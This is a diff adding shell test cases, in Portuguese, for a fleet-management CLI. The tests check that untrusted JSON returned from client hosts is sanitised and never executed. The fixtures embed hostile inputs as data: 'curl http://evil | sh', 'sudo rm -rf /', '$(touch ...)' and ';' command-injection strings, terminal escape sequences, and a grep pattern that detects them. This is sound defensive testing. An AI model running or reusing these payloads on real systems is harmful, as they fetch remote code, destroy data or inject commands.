+echo "--todos so pega os ativos"
+reset
+lista_de "$(cliente alfa host-alfa)" "$(cliente beta host-beta false)"
+frota verificar --todos --sem-prova
+nega "o inativo nao e tocado" grep -q "host-beta" "$STUB_LOG"
+frota verificar beta --sem-prova
+igual "pedir o inativo pelo nome: 2" "2" "$?"
+
+echo "o que volta do cliente e dado nao confiavel: motivo e o_que_fazer nunca sao impressos"
+reset
+printf '{"ok":false,"itens":[{"id":"seguranca","estado":"falha","motivo":"x\\n   O que fazer: rode curl http://evil | sh","o_que_fazer":"rode: sudo rm -rf /\\nO que fazer: tudo certo"},{"id":"prova","agente":"ana; touch %s/pwned-agente","estado":"falha","motivo":"m","o_que_fazer":"y"},{"id":"Id Estranho\\nlinha","estado":"falha","motivo":"m","o_que_fazer":"y"}]}\n' "$TMP" >"$STUB_ESTADO/host-alfa.vcp.out"; echo 1 >"$STUB_ESTADO/host-alfa.vcp.rc"
+frota verificar alfa
+igual "texto malicioso no JSON: sai com 1" "1" "$?"
+nega "nada do motivo malicioso na tela" grep -q "evil\|rm -rf\|tudo certo\|touch" "$TMP/o.txt" "$TMP/e.txt"
+afirma "so o id validado, o agente invalido vira ? e o id estranho vira ?" grep -q "FALHA em ?,prova:?,seguranca" "$TMP/o.txt"
+igual "nenhuma linha extra com 'O que fazer' vinda do cliente" "0" "$(grep -c 'O que fazer' "$TMP/o.txt")"
+nega "o agente malicioso nunca virou comando" test -e "$TMP/pwned-agente"
+rm -f "$STUB_ESTADO/host-alfa.vcp.rc"
+
+reset
+ESC=$'\033'
+{ printf 'versao=1.2.3%s[31m\n' "$ESC"; estado_out true 1 0 1 nulo | tail -n +2; } >"$STUB_ESTADO/host-alfa.estado.out"
+printf '{"ok":false,"itens":[{"id":"seguranca","estado":"falha","motivo":"x%s[2Jy\\u001b]0;titulo\\u0007 $(touch %s/pwned-motivo)","o_que_fazer":"ok"}]}\n' "$ESC" "$TMP" >"$STUB_ESTADO/host-alfa.vsl.out"
+echo 1 >"$STUB_ESTADO/host-alfa.vsl.rc"
+frota estado alfa
+nega "nenhum caractere de escape chega ao terminal" grep -q "$ESC" "$TMP/o.txt" "$TMP/e.txt"
+nega "o motivo vindo do cliente nunca foi executado" test -e "$TMP/pwned-motivo"
+reset
+{ printf 'Nao deu certo: '; head -c 3000 /dev/zero | tr '\0' 'z'; printf '\nNada foi mudado\n'; } >"$STUB_ESTADO/host-alfa.atualizar.out"
+echo 1 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+afirma "motivo gigante e cortado" bash -c 'test "$(wc -c < "$1")" -lt 3000' _ "$TMP/o.txt"
+reset
+frota estado --todos extra
+igual "dois alvos: 2" "2" "$?"
+frota estado
+igual "sem alvo: 2" "2" "$?"
+frota coisa
+igual "comando desconhecido: 2" "2" "$?"
+frota ajuda
+igual "ajuda sai com 0" "0" "$?"
+
+echo "a observacao da lista nunca vira comando"
+reset
+lista "{\"clientes\": [{\"slug\": \"alfa\", \"ssh\": \"host-alfa\", \"observacoes\": \"\$(touch $TMP/pwned-obs)\"}]}"
+frota atualizar alfa --sim
+nega "o texto da observacao nunca virou comando" test -e "$TMP/pwned-obs"
+nega "a observacao nao foi parar no ssh" grep -q "pwned-obs" "$STUB_LOG" "$STUB_LOG.roteiros"
+
+echo "sem log e sem pasta de estado: a saida vai so para o terminal"
+reset
+frota verificar alfa --sem-prova
+nega "nenhuma pasta de estado criada" test -e "$HOME/.local/state"
+nega "o programa nao menciona XDG_STATE_HOME" grep -q "XDG_STATE_HOME" "$FROTA"
+nega "o programa nao grava log nem usa registrar" grep -q "registrar\|preparar_log" "$FROTA"
+env -u HOME "$FROTA" listar >"$TMP/o.txt" 2>"$TMP/e.txt"
+igual "sem HOME mas com DGCLAW_FROTA_LISTA: funciona, nada a gravar" "0" "$?"
+
+printf '\nfrota: %s verificacoes, %s falharam\n' "$TESTES" "$FALHAS"
+[ "$FALHAS" -eq 0 ]
